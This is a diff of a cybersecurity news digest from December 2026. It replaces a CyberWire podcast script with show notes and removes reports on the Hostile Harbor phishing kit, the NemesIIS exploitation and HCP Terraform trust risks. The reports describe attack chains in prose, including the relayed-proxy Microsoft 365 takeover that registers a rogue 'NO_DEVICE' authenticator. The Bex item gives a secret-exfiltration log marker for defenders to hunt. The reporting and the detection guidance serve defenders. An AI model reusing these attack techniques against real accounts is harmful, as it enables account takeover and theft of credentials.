 > Threat actors are automating attacks against a critical Microsoft
 
-Police takedowns hit Akira ransomware and Ukrainian deepfake scam centers. Brussels sanctions an Iranian cyber unit over European supermarket fridge hacks. Self-spreading malware automates NemesIIS server exploits, while agentic AI accelerates a supply chain hit on Deutz AG. Endor Labs rolls out Cryptographic Bill of Materials exports, and the Hostile Harbor kit automates Microsoft 365 takeovers. Plus, Kryptos Logic is accused of supplying zero-days to Intellexa, and top cryptographers urge Anthropic and OpenAI to lift AI research curbs. Our guest is Nicholas Holland, Chief Product Officer of Pindrop, discussing the AI agent problem enterprises don’t know they have yet. Apple hits pause on always-listening Apple Watch AI features.
+Police takedowns hit Akira ransomware and Ukrainian deepfake scam centers. Brussels sanctions an Iranian cyber unit over European supermarket fridge hacks. Self-spreading malware automates NemesIIS server exploits, while agentic AI accelerates a supply chain hit on Deutz AG. Endor Labs rolls out Cryptographic Bill of Materials exports, and the Hostile Harbor kit automates Microsoft 365 takeovers. Plus, Kryptos Logic is accused of supplying zero-days to Intellexa, and top cryptographers urge Anthropic and OpenAI to lift AI research curbs. Our guest is Nicholas Holland, Chief Product Officer of Pindrop, discussing the AI agent problem enterprises don't know they have yet. Apple hits pause on always-listening Apple Watch AI features.
 
-Today is Tuesday December 15th 2026. I’m Dave Bittner. And this is your CyberWire Intel Briefing.
+Remember to leave us a 5-star rating and review in your favorite podcast app.
 
-International law enforcement disrupts Akira ransomware infrastructure.
+Miss an episode? Sign-up for our daily intelligence roundup, Daily Briefing, and you’ll never miss a beat. And be sure to follow CyberWire Daily on LinkedIn.
 
-Following a three-year investigation, Europol and Eurojust coordinated a December 9, 2026 crackdown against the Akira ransomware group across Europe, North America, and Asia. Authorities from thirteen countries, supported by private cybersecurity firms, seized or disrupted over three hundred servers and domains, imaged more than 750 servers, and confiscated over EUR 3 million in cryptocurrency and fiat currency. Romanian police also arrested one suspected bulletproof hosting provider linked to the operation.
+CyberWire Guest
 
-Unlike typical ransomware-as-a-service affiliates, Akira operates as a tightly structured, Russia-based enterprise with dedicated divisions for intrusion, software development, and psychological extortion. Active since March 2023, the group has compromised over 12 thousand businesses globally and extorted roughly EUR 355 million.
+On today’s Industry Voices segment, we are joined by Nicholas Holland, Chief Product Officer of Pindrop, discussing the AI agent problem enterprises don't know they have yet.
 
-For defenders, the operation strips away key backend infrastructure and yields recovered logs, wallets, and victim notifications—providing valuable intelligence to identify compromises and blunt an organization causing billions in collateral damage.
+Selected Reading
 
-Ukrainian police dismantle deepfake and romance scam call centers.
+Ransomware group ‘Akira’ targeted in global operation - Actions across multiple jurisdictions lead to one arrest, infrastructure taken down and seizures of assets including cryptocurrency wallets (Europol)
 
-Social engineering meets generative AI as Ukrainian authorities detain 42 suspects across two separate fraud operations. According to the Security Service of Ukraine (SBU), agents raided seven apartment offices in Vinnytsia, arresting two organizers and 32 accomplices—including minors—who ran dating-site extortion and dark-web-sourced schemes while coordinating offline to evade detection.
+Ukraine busts call center networks that used deepfakes, dating scams to steal money (The Record)
 
-Separately, Ukraine’s National Police disrupted a Kyiv-based call center that used face-swapping deepfakes to impersonate government officials, tricking foreign nationals into transferring savings to criminal-controlled accounts. Police detained eight suspects and seized hardware, cryptocurrency wallet access cards, cash, and a firearm.
+EU Sanctions Iranian Hacking Group Over Fridge Cyber-Attacks (Infosecurity Magazine)
 
-The raids reflect Kyiv’s aggressive push under new criminal penalties—and follow recent anti-corruption probes that exposed officials taking bribes to shield scam networks—underscoring how low-cost AI tools are supercharging traditional phone fraud.
+Hackers automate NemesIIS exploitation with self-spreading malware (Bleeping Computer)
 
-EU sanctions Iranian cyber unit over European supermarket refrigeration attacks.
+Supply Chain Attack on Engine Manufacturer Impacts Hundreds of Organizations (SecurityWeek)
 
-Industrial control systems in retail infrastructure are squarely in the crosshairs after the Council of the European Union sanctioned the Iran-linked hacking group Shahid Kaveh and three senior commanders. The measures follow sabotage cyberattacks in October and November that disrupted refrigeration controllers across seven hundred supermarkets in France and other European countries.
+Introducing Cryptographic Bill of Materials (CBOM) exports (Endor Labs)
 
-Operating within the Electronic and Cyber Centre of Iran’s Islamic Revolutionary Guard Corps (IRGC-CEC), Shahid Kaveh was targeted alongside IRGC-CEC head Hamid Reza Lashgarian and officers Reza Salarvand and Mahdi Lashgarian. The sanctions impose EU travel bans, asset freezes, and strict prohibitions on financial dealings.
+Hostile Harbor Phishing Kit: Scripted Account Takeover (Huntress)
 
-Following Paris’s November attribution, Brussels’ broader designation underscores how exposed operational technology in everyday commercial supply chains has become to state-sponsored disruption.
+US Security Firm Accused of Arming Predator Spyware Maker With Zero-Days (SecurityWeek)
 
-Self-spreading worm automates NemesIIS exploitation across global servers.
+Top Cryptographers Call for Loosening of AI Research Restrictions (Infosecurity Magazine)
 
-Threat actors are automating attacks against a critical Microsoft .NET Framework and Internet Information Services (IIS) vulnerability—tracked as CVE-2026-142748 and dubbed NemesIIS—using self-spreading malware. According to ESET researchers, the worm, named NemesIIS Autohunt, queries country-specific IP ranges across 74 nations, scanning ports 80 and 443 to fingerprint vulnerable ASP.NET servers and deploy an undisclosed next-stage loader.
+Apple Delaying AI Listening Features on Apple Watch After Backlash (404 Media)
 
-Simplified Chinese status messages suggest the operators are of Chinese origin, though separate campaigns—including an AI-assisted intrusion into 81 US government servers—are also exploiting the flaw at scale, affecting over three thousand organizations.
+Share your feedback.
 
-Because IIS underpins widely used enterprise services like Exchange and SharePoint, defenders face steep risks. Microsoft released patches on December 8 and 10, and administrators must immediately update, rotate ASP.NET machine keys, and hunt for existing compromises.
+What do you think about CyberWire Daily? Please take a few minutes to share your thoughts with us by completing our brief listener survey. Thank you for helping us continue to improve our show.
 
-Agentic AI accelerates supply chain attack against engine maker Deutz AG.
+Want to hear your company in the show?
 
-Autonomous offensive tooling is compressing attacker iteration cycles, as Microsoft reports threat actors compromised an update domain for German engine manufacturer Deutz AG to distribute credential-stealing malware. Beginning December 2, attackers breached deutz-diagnose[.]de—used to update the company’s official SerDia diagnostic software—infecting over a thousand devices across hundreds of enterprises.
+N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at sponsor.thecyberwire.com.
 
-According to Microsoft, the campaign was likely automated using an agentic offensive framework derived from Artex, revising and redeploying Visual Basic Script payloads seven times in under two hours. The malware established persistence via the Startup folder to harvest browser sessions, cloud credentials, Secure Shell (SSH) keys, and developer tokens.
-
-Defenders using SerDia must immediately disable the updater, isolate affected endpoints, rebuild compromised systems, and rotate exposed credentials.
-
-Endor Labs adds Cryptographic Bill of Materials exports to aid post-quantum readiness.
-
-As federal regulators accelerate timelines for post-quantum cryptography, Endor Labs now enables security teams to export a Cryptographic Bill of Materials (CBOM) in CycloneDX 1.6 or 1.7 format alongside a standard Software Bill of Materials (SBOM). According to the company, the capability traces cryptographic algorithms—including quantum-vulnerable RSA, Elliptic Curve Digital Signature Algorithm (ECDSA), and Diffie-Hellman—down to the exact file and line number in both proprietary code and open-source dependencies.
-
-Each exported entry logs the algorithm’s National Institute of Standards and Technology (NIST) quantum security level, allowing teams to query vulnerabilities via command-line tools, continuous integration pipelines, or AI coding agents.
-
-With the National Security Agency (NSA) requiring Commercial National Security Algorithm (CNSA) 2.0 compliance for new National Security Systems purchases starting January 1, 2027, automated cryptographic inventorying gives vendors a concrete path to locate and remediate hidden encryption risks before harvest-now, decrypt-later threats materialize.
-
-Hostile Harbor phishing kit automates Microsoft 365 account takeovers.
-
-Security firm Huntress is tracking Hostile Harbor, an adversary-in-the-middle phishing kit behind over 2,890 successful logins across 265 organizations. Likely a customized variant of RedLogin, the kit routes victims through legitimate Microsoft OAuth error redirects and city-matched residential proxies—sidestepping location-based Conditional Access checks.
-
-Within 18 seconds of capturing a session token, Hostile Harbor scripts its own persistence by enrolling an attacker-controlled authenticator named NO_DEVICE in Microsoft’s My Sign-Ins portal, ensuring access survives password resets and session revocations.
-
-For defenders, traditional IP blocking and standard multifactor authentication fall short against relayed residential traffic. Huntress urges organizations to enforce phishing-resistant authentication—such as FIDO2 security keys or passkeys—restrict security-information registration to compliant devices, and monitor sign-in logs for rapid datacenter MFA enrollments.
-
-Report accuses US firm Kryptos Logic of supplying zero-day exploits to Intellexa.
-
-The grey-market vulnerability trade is back under scrutiny after Amnesty International and Lighthouse Reports accused US cybersecurity firm Kryptos Logic of supplying iOS and Android zero-day exploits to Intellexa, maker of the Predator spyware. Drawing on court records and forensic analysis, investigators linked Kryptos’s exploits to confirmed Predator attacks against journalists and opposition figures in Greece, Egypt, and Angola between 2021 and 2024—even after Washington added Intellexa to the Commerce Department Entity List in July 2023.
-
-Kryptos Logic—best known for helping halt the 2017 WannaCry outbreak—denied selling spyware or malware, stating it severed ties following March 2024 Treasury sanctions and questioned its visibility into downstream use.
-
-Investigators also found Kryptos-linked exploits later surfaced in Russian state-sponsored operations and Intellexa’s 2025 DarkSword campaign, highlighting how commercial zero-days can proliferate far beyond their original buyers.
-
-Top cryptographers urge Anthropic and OpenAI to lift research restrictions.
-
-Two hundred leading cryptographers are pushing back against guardrails that block them from using frontier AI models to probe widely used encryption algorithms. In a December 11 open letter, the researchers urged Anthropic and OpenAI to grant the cryptography community access under narrow safeguards, arguing that preventing defenders from hunting mathematical and algorithmic flaws hands an asymmetric advantage to adversaries using unrestricted models.
-
-The restrictions followed US government orders after the AI labs discovered unspecified weaknesses in internet encryption—findings that prompted the National Security Agency (NSA) to urge an immediate shift to post-quantum cryptography for National Security Systems. Meanwhile, the Cybersecurity and Infrastructure Security Agency (CISA) and partners maintained that the advances pose no immediate, widespread threat.
-
-With reports suggesting government intervention delayed industry briefings by six weeks—and Chinese labs reportedly only six months behind—researchers warn that stifling defensive testing leaves critical infrastructure exposed.
-
-Stick with us after the break we are joined by Nicholas Holland, Chief Product Officer of Pindrop, discussing the AI agent problem enterprises don’t know they have yet.
-
-Recently I sat down with Nicholas Holland, Chief Product Officer of Pindrop, discussing the AI agent problem enterprises don’t know they have yet. Here’s our conversation.
-
-If you enjoyed this conversation and would like to hear the full interview, be sure to check the show notes.
-
-Apple hits pause on always-listening Apple Watch AI features.
-
-Cupertino’s carefully curated privacy halo hit a snag Monday after Apple delayed the public rollout of Live Rewind and Siri Recap—two always-listening AI features for the Apple Watch Series 12 and Ultra 4. According to 404 Media, the delay follows reporting that demonstrated how easily Siri Recap could silently transcribe and summarize strangers’ coffee-shop conversations, including holiday plans and personal details, without any visual or auditory warning.
-
-While Apple emphasized that the opt-in tools process audio inside on-device Secure Exclaves and immediately delete recordings, those guardrails do little for unconsenting bystanders—a legal headache in two-party consent states that quickly drew scrutiny from regulators in New Hampshire and Illinois.
-
-Apple says the features will remain in beta while it refines them based on community feedback, proving that even a privacy-first giant can’t quietly turn every wrist into a wiretap without someone overhearing.
-
-And that’s the CyberWire.
-
-We’d love to know what you think of this podcast. Your feedback ensures we deliver the insights that keep you a step ahead in the rapidly changing world of cybersecurity. If you like the show, please share a rating and review in your podcast app. Please also fill out the survey in the show notes or send an email to cyberwire@n2k.com
-
-N2K’s lead producer is Liz Stokes. We’re mixed by Tré Hester, with original music by and sound design Elliott Peltzman. Our contributing host is Maria Varmazis. Our executive producer is Jennifer Eiben. Peter Kilpe is our publisher. And I’m Dave Bittner. Thanks for listening.
+The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
 
 ### [Hackers breach Redsys payment gateway, 500,000 credit cards exposed](https://www.bleepingcomputer.com/news/security/hackers-breach-redsys-payment-gateway-500-000-credit-cards-exposed/)
 2026-12-15 · Bleeping Computer
@@ -3345,14 +3553,6 @@ Evidence: press · single source · excerpt only
 
 Good catch by Steve Alder over on HIPAA Journal: Three threat actors (two ransomware groups and one data theft and extortion group) have added Praxis EMR to their data leak sites. The Insomnia ransomware group added Praxis EMR to its data leak site in early October 2026. Insomnia’s attack is estimated to have occurred on...
 
-### [Mailbird tells Windows users to reinstall OS after malware found in official downloads](https://www.theregister.com/security/2026/12/15/mailbird-tells-windows-users-to-reinstall-os-after-malware-found-in-official-downloads/5316702)
-2026-12-15 · The Register Security
-Evidence: press · single source · full text
-
-> However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware...
-
-Email client maker Mailbird is advising some Windows users to reinstall their operating system after hackers slipped malware into its official software downloads and in-app updates. In a security advisory, the company said Windows x64 installation and update packages for version 4.38.2 of Mailbird Next, its newer email client, had been modified to include malware. The dodgy downloads and their legitimate counterparts both carried the 4.38.2 version number, so running that version doesn't necessarily mean a user's machine is infected. Mailbird says it has notified all potentially affected customers, but hasn't said how many there are and didn’t respond to The Register’s questions. Mac and mobile users escaped the attack. The company released version 4.39.1, which automatically checks for and removes the identified malware and displays an in-app security alert if it finds anything nasty lurking on the machine. However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware doesn't rule out the possibility that attackers made other changes to their machines. The malware appears to have given whoever was behind the attack a foothold on infected computers rather than being designed specifically to pilfer emails. "It was a broad access malware and not specifically targeting Mailbird email/data," the company said. "We cannot confirm whether that potential access was used on any individual computer." Affected customers are also being advised to change passwords for email and other sensitive accounts from a separate, trusted device, revoke active sessions and app passwords where possible, and review which applications have access to their accounts. Mailbird said it removed the compromised downloads from their original URLs and notified Cloudflare and the relevant DNS providers in an effort to disrupt the malware's communications. The company has also published two domains associated with the malware and the SHA-256 hash of the tampered installer to help enterprise security teams identify potentially compromised machines. It cautioned, however, that connections to the primary malware domain aren't necessarily evidence of data theft, and that an absence of such connections in logs doesn't rule out compromise. While Mailbird says it has investigated the root cause of the incident, reverse-engineered the malware, and introduced additional security measures, it hasn't publicly explained how the attackers were able to tamper with its software packages in the first place, or how long the malicious downloads were available. Mailbird did not respond to The Register's questions. For Mailbird, customers who dutifully kept their software up to date, the prospect of reinstalling an entire operating system as a result is a particularly bitter pill to swallow. ®
-
 ### [Bex Supply Chain Attack Dumps Production Secrets Into Public GitHub Actions Logs](https://thehackernews.com/2026/12/bex-supply-chain-attack-dumps.html)
 2026-12-15 · The Hacker News
 Evidence: press · 3 sources · full text
@@ -3388,72 +3588,6 @@ Generation 3 - Using the organization's GitHub App identity, bex-co[bot], to cre
 Every secret reachable by an affected workflow and matching the harvester's filter should be treated as exposed, Socket said, urging the broader ecosystem to search CI logs for EXFILB64:: (which appear in the build logs) and for long unexplained Base64 runs.
 
 "Treat build logs as an egress channel in your threat model," it added. "If a repository is public, its logs are public, and encoded output defeats value-based secret masking."
-
-### [Phishing kit hijacks 2,800 Microsoft 365 accounts in automated attacks](https://www.bleepingcomputer.com/news/security/phishing-kit-hijacks-2-800-microsoft-365-accounts-in-automated-attacks/)
-2026-12-15 · Bleeping Computer
-Evidence: press · single source · full text
-
-> According to Huntress' analysis, Hostile Harbor's infrastructure overlaps with RedLogin, another phishing operation that was uncovered by Push Security, but "the attack chain...
-
-A phishing kit called Hostile Harbor has been used to automate more than 2,800 Microsoft 365 account takeovers across 265 organizations, establishing persistent access in just 18 seconds.
-
-Hostile Harbor is an adversary-in-the-middle (AitM) phishing kit that relies on scripts to take control of the accounts.
-
-Researchers at managed detection and response (MDR) company Huntress identified the malicious activity in September, but there are reports that it dates back to February.
-
-According to Huntress' analysis, Hostile Harbor's infrastructure overlaps with RedLogin, another phishing operation that was uncovered by Push Security, but "the attack chain features significant developments in tradecraft."
-
-Attack chain
-
-The attacks begin with malicious emails reaching targets from previously compromised business contacts, attaching invoices, e-signature requests, and document-sharing notifications.
-
-The links in the messages abuse legitimate services such as SendGrid, Google, Smartsheet, OneDrive, and Microsoft's authentication platform to redirect victims to phishing pages to avoid triggering security alerts.
-
-Huntress notes that the attacker generates legitimate Microsoft authentication URLs used in the phishing emails by registering applications in their own Microsoft tenants beforehand.
-
-The researchers associated 11 such applications with Hostile Harbor attacks, each used for up to nearly two weeks.
-
-The PHP-based phishing pages resemble a normal Microsoft sign-in page and use Cloudflare Turnstile, IP filtering, and anti-analysis mechanisms to filter out researchers, bots, and security scanners.
-
-When the victim enters their credentials on the phishing page, the kit relays their passwords through residential proxies located in the victim's area to evade location-based Conditional Access blocks.
-
-Once the victims approve a multi-factor authentication (MFA) request, the resulting token is sent to the attacker’s infrastructure.
-
-The kit uses this capability to register an attacker-controlled TOTP authenticator named ‘NO_DEVICE,’ enabling persistent access to the account even after a password reset or session revocation.
-
-The registration can complete in just 18 seconds, leaving victims little time to realize the breach and take action.
-
-“The quickest follow-on sign-in we saw, from a different datacenter address, hit office.com 18 seconds after the kit's first sign-in,” Huntress said, adding that “the median was 3.5 minutes.”
-
-The fully automated takeover path was followed in roughly 80% of the instances Huntress observed.
-
-In the post-compromise phase, attackers attempt to access mailboxes, create inbox rules to conceal specific emails, and access SharePoint and Microsoft 365 administrative services.
-
-To defend against Hostile Harbor and similar kits, Huntress recommends adopting phishing-resistant MFA such as FIDO2 security keys and passkeys, using Conditional Access policies, and restricting OAuth applications.
-
-Monitoring should be set for unexpected authenticator registrations, multiple account sign-ins from the same datacenter IP address, unusual OAuth authentication failures, rapid session handoffs, and suspicious inbox rules.
-
-In cases where a compromise is confirmed, all active sessions should be revoked, tokens refreshed, and passwords reset.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Microsoft 365 flaw let hackers spoof 100+ brands in phishing emails
-
-Device-code phishing campaign plants rogue devices in 305 Entra tenants
-
-Inside Modern Phishing Kits Built to Steal Microsoft 365 Sessions
-
-Fake paid expert interviews impersonate brands to steal Google logins
-
-Microsoft fixes Microsoft 365 bug blocking access to Office apps
 
 ### [Why you shouldn’t leave kids alone with AI chatbots](https://www.malwarebytes.com/blog/ai/2026/12/why-you-shouldnt-leave-kids-alone-with-ai-chatbots)
 2026-12-15 · Malwarebytes Labs
@@ -3528,90 +3662,6 @@ Here's a Copilot explainer:
 That means you can share a Rewind URL that shows your breach history without disclosing your email address. That does, of course, show which breaches you've been in, so don't share it if that's a problem for you. Breaches flagged as sensitive never appear in public results so should also never end up in a Rewind link, but if someone reconstructs the URL and manually adds them in, they'll be filtered out before the Rewind plays anyway.
 
 Building Rewind was just a fun little exercise to try and add a bit more interest to the way data breaches are presented at a time where everyone is talking about them. I don't know if it'll stick around after Xmas, we'll see what the feedback is like. Feel free to open issues or submit PRs in the repo too if you have any brilliant ideas. I've built all this with GitHub Copilot on Astra 6.3, but at the rate things are changing, there'll probably be an even better approach by the time you read this. Until then, have some fun with it, and I hope you enjoy this little project.
-
-### [Trend Micro discloses data breach after NemesIIS attacks](https://www.bleepingcomputer.com/news/security/trend-micro-discloses-data-breach-after-nemesiis-attacks/)
-2026-12-15 · Bleeping Computer · TrendAI
-Evidence: press · 36 sources · full text
-
-> The critical vulnerability, tracked as CVE-2026-142748, has been exploited in widespread attacks since its disclosure on December 8, allowing threat actors to compromise...
-
-Cybersecurity company Trend Micro warns it suffered a data breach after threat actors exploited the widely targeted Microsoft IIS NemesIIS vulnerability to steal customer information, including partner portal credentials.
-
-The critical vulnerability, tracked as CVE-2026-142748, has been exploited in widespread attacks since its disclosure on December 8, allowing threat actors to compromise thousands of servers, steal credentials, and deploy ransomware and other malware.
-
-In a security notice published Tuesday on its Japanese website, Trend Micro confirmed that it was among the organizations impacted by attacks exploiting the vulnerability.
-
-The cybersecurity company says it identified more than 50,000 assets across its corporate group potentially impacted by the vulnerability and implemented defensive measures.
-
-While Trend Micro detected and contained attempted attacks early on, threat actors still stole customer information from one of its affected Microsoft IIS servers.
-
-In a statement to BleepingComputer, Trend Micro confirmed that the compromised server was a resource server for Japan and that the breach was discovered during efforts to patch and mitigate the NemesIIS vulnerability.
-
-"Through this process, we found that a specific resource server for Japan was impacted. In line with our responsibilities, Trend Micro addressed the issue on the affected server and directly notified the affected parties," a Trend Micro spokesperson told BleepingComputer.
-
-"Trend Micro is actively ensuring that its SaaS products and services have been properly mitigated and protected."
-
-The exposed data is associated with the company's partner portal and includes first and last names, company names, email addresses, usernames, and partner portal login passwords.
-
-Trend Micro's partner portal provides business partners with access to sales tools, training resources, licensing information, and lead generation campaigns.
-
-Trend Micro says it has since reset all affected passwords and has not detected any unauthorized logins using the exposed information.
-
-However, the company is urging impacted customers to change passwords on other services where they have been reused and to watch for phishing emails impersonating Trend Micro.
-
-Trend Micro says the incident has not affected its products, services, or customer contracts, and that it is notifying affected customers individually. It has also reported the incident to the authorities.
-
-The company has not disclosed how many customers were impacted, when the breach occurred, or whether the exposed passwords were hashed, encrypted, or stored in plaintext. It is also unclear whether the breach impacted customers globally or only those in Japan.
-
-BleepingComputer contacted Trend Micro with questions about the breach and will update the story if we receive a response.
-
-Widespread NemesIIS attacks
-
-NemesIIS is a critical remote code execution vulnerability (CVSS score: 9.8) in Microsoft's Internet Information Services (IIS) web server and ASP.NET Framework that Microsoft patched as part of its December 8 Patch Tuesday security updates.
-
-The vulnerability was discovered by Searchlight Cyber security researcher Adam Kues with assistance from OpenAI's Daybreak AI models.
-
-The NemesIIS flaw allows unauthenticated attackers to remotely execute code on vulnerable servers using a single HTTP request without requiring user interaction.
-
-As the vulnerability is in the underlying platform, it impacts numerous enterprise applications, including Microsoft Exchange's Outlook Web App, Remote Desktop Web Access, and Windows Server Update Services (WSUS).
-
-Threat actors began widely exploiting NemesIIS within hours of its disclosure, deploying web shells, cryptocurrency miners, credential-stealing tools, and Mallox ransomware.
-
-Attackers have also stolen ASP.NET machine keys to maintain access to breached servers even after the vulnerability has been patched.
-
-Some threat actors are using ARTEX, an open-source AI-powered penetration testing framework, to automate exploitation, with cybersecurity firm Binary Defense observing more than 4,000 nodes conducting mass exploitation.
-
-On December 12, managed detection and response firm Huntress reported that NemesIIS attacks had already impacted at least 3,395 servers across 3,066 organizations.
-
-Yesterday, ESET reported that threat actors are using self-spreading malware dubbed NemesIIS Autohunt to automatically discover and compromise vulnerable servers across 74 countries.
-
-The widespread exploitation prompted warnings from both the U.S. Cybersecurity and Infrastructure Security Agency (CISA) and the UK's National Cyber Security Centre (NCSC), urging organizations to secure vulnerable systems immediately.
-
-CISA also added NemesIIS to its Known Exploited Vulnerabilities catalog, ordering federal agencies to patch affected servers by December 12.
-
-Administrators are strongly advised to install Microsoft's December 8 .NET Framework security updates and the December 10 emergency IIS updates, and then reboot servers.
-
-Organizations should also investigate previously exposed servers for signs of compromise and rotate ASP.NET machine keys, as installing security updates will not detect or mitigate previous breaches.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Ryanair data breach at payment provider impacts 500,000 passengers
-
-ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
-
-Nestlé investigates cyberattack claimed by two hacking groups
-
-Woolworths discloses data breach affecting up to 14 million Australians
-
-Chainalysis says breach exposed credentials for all customers
 
 ### [Pendlock Backdoor Waits for Attacker Sign-Off Before Deploying](https://www.infosecurity-magazine.com/news/pendlock-rust-backdoor-attacker/)
 2026-12-15 · Infosecurity Magazine
@@ -3804,116 +3854,6 @@ But the bigger shift may be how many people can now hack at all. Now anyone with
 Here is the reassuring part. What actually gets breached still comes down to familiar gaps: unpatched systems, weak access controls, and people tricked into handing over credentials. Attacks are rarely outrunning well-run defenses. The fundamentals still decide most outcomes, so doing them well matters more than ever.
 
 [CONTINUED] Read the blog post with the other points:https://blog.knowbe4.com/ai-cybersecurity-2027-leaders-prepare
-
-### [Cloud security: Credentials can be rotated, but trust can't](https://www.bleepingcomputer.com/news/security/cloud-security-credentials-can-be-rotated-but-trust-cant/)
-2026-12-15 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Which means, unfortunately, that attacks like these are likely to only get more frequent
-
-Once in a while, an email arrives in your mailbox containing a dryly worded letter that alerts you to a breach and asks you to rotate credentials. Whether you’re a consumer asked to change a password, or an admin asked to regenerate a key, if you’ve spent meaningful time on the internet, these emails come as no surprise.
-
-And most of the time, this is the right fix, because what the attackers took are secrets. Replace a stolen one, and it stops working. Then, you carry on, thinking to yourself that this AI thing really made the defenders’ jobs much harder.
-
-When a cloud provider trusts an external platform to issue short-lived credentials, rotating stored secrets is not enough. Security teams must also know which identities that platform can assume, what those identities can access, and how to revoke that trust.
-
-A trust holds no secret to replace
-
-Consider incidents like last week’s HCP Terraform breach. An email arrives, but it’s different, because it’s not just about keys. It’s about trust.
-
-Under OpenID Connect (OIDC) federation, an AWS role, an Entra app, or a Google Cloud workload identity pool trusts an issuer; conditions on the token's subject and other claims determine which jobs receive credentials; and the cloud checks each token against the platform's published public keys.
-
-GitHub Actions, GitLab, and HCP Terraform can all connect to AWS, Azure, and Google Cloud via federated trust relationships. About 5,200 AWS roles and Entra apps in the environments we monitor trust a CI/CD issuer.
-
-Federation removes standing secrets from the pipeline, but at a cost. When a trusted provider is breached, rotating the secrets still leaves you exposed, because as long as whoever is inside the platform can issue tokens for your projects, your clouds will honor them.
-
-In other words, nothing for you to rotate. You can only narrow the trust or revoke it.
-
-Why Access Reviews Fail for AI Agents
-
-User access reviews ask a person to approve a list of entitlements. Apply that to AI agents, API keys, and OAuth tokens, and the gaps grow.
-
-See how Token Security uses agent intent to enforce least privilege all the time.
-
-Read More
-
-HCP Terraform is the live case
-
-As of December 14, 2026, HCP Terraform has been suspended since December 9. We still don’t know exactly what happened or whether it’s connected to the December 5 malicious activity involving HashiCorp’s CI systems.
-
-As of December 11, HashiCorp said a small subset of HCP Terraform customers had been affected and had been notified directly; it has not confirmed that attackers issued workload identity tokens or accessed customers' cloud environments.
-
-It’s a long outage, but an understandable one. It’s not just a mechanical trust we’re talking about, but a human one as well. With what HCP Terraform does, clients have to trust it, so when it comes back online, it has to be secure.
-
-And while HashiCorp already says it found no evidence that Signore1, its release-signing key, was compromised or exfiltrated, we don’t know if that’s also true for the keys HCP Terraform uses to sign the identity tokens that AWS, Azure, and GCP accept.
-
-What you can rotate, for now, is the following:
-
-Workspace variables and variable sets: rotate the credentials in them.
-
-State, which holds secrets that anyone with access to it can read: rotate every secret it contains.
-
-Team, organization, agent, and VCS tokens: revoke and reissue.
-
-As for cloud trust, you need to narrow or revoke it until the situation clears up. In the environments we monitor, that trust tends to lead to admin. In instances where a cloud trusts HCP Terraform directly, more than four in five of the roles and apps that trust it have admin-level access.
-
-Step 1: Find what trusts a CI/CD issuer
-
-AWS: List the OIDC providers trusted by the account, as well as the roles with a trust policy that names a provider.
-
-Azure: look for app registrations whose federated credentials name the issuer. Collect the appId and the service principal's object ID: sign-in logs record both, and role assignments are keyed on the object ID. Run the same check on user-assigned managed identities with az identity federated-credential list, and note each identity's principalId.
-
-Google Cloud: list the providers in each workload identity pool and the service accounts the pool can impersonate.
-
-Then read the subject condition on each result. For a workspace run, HCP Terraform's subject has the form organization:<org>:project:<project>:workspace:<workspace>:run_phase:<phase>. A condition such as organization:acme:project:*:workspace:*:run_phase:* lets any workspace run in the organization take the role.
-
-GitHub Actions: repo:acme/* does the same for the repositories that use the name-only subject. Repos created after July 15, 2026 include the owner and repo IDs in the subject line, so you should check which format each trust expects.
-
-Step 2: Revoke, rotate, then restore
-
-Where operationally feasible, disable the affected federation trust on privileged cloud roles and identities while you investigate. This can prevent new sessions through that trust, but it does not necessarily invalidate credentials already issued.
-
-Identify and contain active sessions using the relevant cloud provider’s incident-response procedures, then rotate potentially exposed stored credentials in order of privilege.
-
-When the service returns, restore the trust only once HashiCorp says the workload identity token keys are either safe or have been rotated. Ideally, restore trust just for named workspaces, as narrowing limits the runs that can take the role.
-
-It leaves the role's permissions unchanged and protects you only as long as the issuer isn’t breached.
-
-Then rotate what the platform stored, ordered by what each credential can reach, admin-capable credentials first:
-
-Secrets in state. State sits inside the breached service and keeps every secret Terraform created readable to anyone with access to it, admin passwords and keys included.
-
-Cloud keys and API tokens in workspace variables and variable sets.
-
-Team, organization, and agent tokens, as well as the VCS connection token.
-
-Step 3: Check what those identities did
-
-Your investigation window should start on December 5, the day HashiCorp identified malicious activity involving its CI systems. Use this as a conservative starting point for your investigation, rather than a confirmed start date for the HCP Terraform compromise.
-
-Review cloud authentication and activity logs for unexpected role assumptions, unfamiliar source IP addresses, unusual resource access, and actions inconsistent with normal workload behavior.
-
-As mentioned before, we don’t know if those incidents are related; if you’re investigating now, better to err on the side of caution.
-
-HashiCorp announced the suspension of HCP Terraform at 16:13 UTC on December 9, but we don’t know whether that’s when the suspension began. Treat federated access after the suspension announcement as a priority for investigation, and verify the actual suspension window, session timing, and any legitimate activity before drawing conclusions.
-
-If you self-host Terraform, the December 5 incident is relevant
-
-HashiCorp's bulletin, published December 7 and last updated December 11, also covers the December 5 malicious activity involving HashiCorp's CI systems, which concerns anyone who installs HashiCorp software, with the exception of Vault Self-Hosted and Terraform Self-Hosted customers. Aikido reported that two HashiCorp bot accounts pushed secret-stealing workflows and tests to 12 of its repositories that day.
-
-HashiCorp recommended that users review activity logs against its indicators of compromise, pin Terraform dependencies with lock files, get providers from official channels such as the Terraform Registry, and avoid automated upgrades for now. So commit .terraform.lock.hcl, because Terraform checks each provider against the checksums recorded there, and don't run terraform init -upgrade yet.
-
-Know what your CI/CD platform can become
-
-Choosing a hosted platform for convenience is sensible. It also means these platforms hold cloud access for every customer whose cloud trusts them, making them targets of some of the most sophisticated attackers out there.
-
-Which means, unfortunately, that attacks like these are likely to only get more frequent.
-
-And it also means that timely response will become increasingly important for both providers and clients. So can you easily list everything your CI/CD platform is allowed to become in your cloud?
-
